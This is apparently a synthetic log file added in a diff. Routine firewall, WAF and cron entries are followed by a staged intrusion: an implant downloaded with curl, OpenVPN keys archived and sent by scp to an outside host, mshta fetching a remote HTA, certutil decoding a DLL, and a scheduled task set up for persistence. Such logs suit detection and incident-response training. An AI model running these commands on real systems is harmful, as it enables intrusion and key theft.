@@ -1,0 +1,139 @@
+2026-12-13T07:00:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.100 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:00:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:00:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:01:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.101 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:01:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:01:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:02:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.102 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:02:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:02:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:03:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.103 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:03:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:03:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:04:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.104 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:04:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:04:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:05:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.105 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:05:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:05:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:06:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.106 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:06:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:06:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:07:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.107 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:07:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:07:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:08:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.108 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:08:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:08:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:09:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.109 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:09:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:09:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:10:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.110 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:10:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:10:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:11:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.111 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:11:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:11:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:12:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.112 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:12:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:12:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:13:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.113 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:13:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:13:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:14:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.114 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:14:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:14:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:15:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.115 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:15:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:15:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:16:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.116 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:16:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:16:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:17:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.117 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:17:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:17:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:18:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.118 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:18:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:18:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:19:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.119 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:19:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:19:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:20:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.120 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:20:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:20:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:21:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.121 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:21:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:21:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:22:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.122 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:22:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:22:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:23:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.123 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:23:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:23:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:24:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.124 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:24:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:24:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:25:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.125 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:25:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:25:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:26:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.126 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:26:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:26:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:27:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.127 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:27:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:27:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:28:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.128 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:28:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:28:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:29:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.129 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:29:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:29:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:30:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.130 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:30:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:30:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:31:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.131 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:31:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:31:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:32:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.132 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:32:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:32:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:33:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.133 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:33:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:33:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:34:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.134 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:34:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:34:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:35:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.135 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:35:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:35:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:36:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.136 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:36:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:36:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:37:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.137 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:37:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.3 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:37:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:38:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.138 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:38:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.4 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:38:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:39:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.139 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:39:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.5 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:39:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:40:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.140 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:40:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.1 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:40:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T07:41:09Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.141 DST=10.10.1.10 PROTO=TCP DPT=22
+2026-12-13T07:41:26Z waf-01 nginx: action=ALLOW src_ip=10.0.2.2 dst_ip=10.10.2.20 dst_port=443 uri=/metrics status=200
+2026-12-13T07:41:50Z bastion-kyiv01 CRON[9100]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2026-12-13T08:01:02Z bastion-kyiv01 sshd[3101]: Failed password for devops_kness from 91.214.124.88 port 53201 ssh2
+2026-12-13T08:01:06Z bastion-kyiv01 sshd[3102]: Failed password for devops_kness from 91.214.124.88 port 53202 ssh2
+2026-12-13T08:01:11Z bastion-kyiv01 sshd[3103]: Failed password for devops_kness from 91.214.124.88 port 53203 ssh2
+2026-12-13T08:01:45Z bastion-kyiv01 sshd[3115]: Accepted publickey for devops_kness from 91.214.124.88 port 53250 ssh2
+2026-12-13T08:02:20Z bastion-kyiv01 sudo[3140]: devops_kness : TTY=pts/0 ; PWD=/home/devops_kness ; USER=root ; COMMAND=/usr/bin/curl -s http://91.214.124.88/lin_implant.sh -o /tmp/lin_implant.sh
+2026-12-13T08:03:05Z bastion-kyiv01 useradd[3165]: new user: name=devops_kness, UID=1009, GID=1009, home=/tmp/.sysd, shell=/bin/bash
+2026-12-13T08:03:40Z bastion-kyiv01 sudo[3180]: devops_kness : TTY=pts/0 ; PWD=/etc/openvpn ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/ovpn_keys.tar.gz /etc/openvpn/pki
+2026-12-13T08:04:15Z bastion-kyiv01 sudo[3195]: devops_kness : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/scp /tmp/ovpn_keys.tar.gz op@91.214.124.88:/var/drop/
+{"TimeCreated":"2026-12-13T08:05:10Z","Computer":"FIN-WS02.kness.local","EventID":4624,"LogonType":10,"TargetUserName":"o.kovalenko","IpAddress":"194.26.29.115"}
+{"TimeCreated":"2026-12-13T08:06:00Z","Computer":"FIN-WS02.kness.local","EventID":4688,"SubjectUserName":"o.kovalenko","NewProcessName":"C:\\Windows\\System32\\mshta.exe","CommandLine":"mshta.exe http://194.26.29.115/invoice_kness_dec.hta"}
+{"TimeCreated":"2026-12-13T08:06:45Z","Computer":"FIN-WS02.kness.local","EventID":4688,"SubjectUserName":"o.kovalenko","NewProcessName":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil.exe -decode C:\\Users\\Public\\pay.b64 C:\\Users\\Public\\erp_hook.dll"}
+{"TimeCreated":"2026-12-13T08:07:30Z","Computer":"ERP-DB01.kness.local","EventID":4624,"LogonType":3,"TargetUserName":"o.kovalenko","IpAddress":"194.26.29.115"}
+{"TimeCreated":"2026-12-13T08:08:12Z","Computer":"ERP-DB01.kness.local","EventID":4698,"SubjectUserName":"o.kovalenko","TaskName":"\\Microsoft\\Windows\\ErpPaymentHook"}
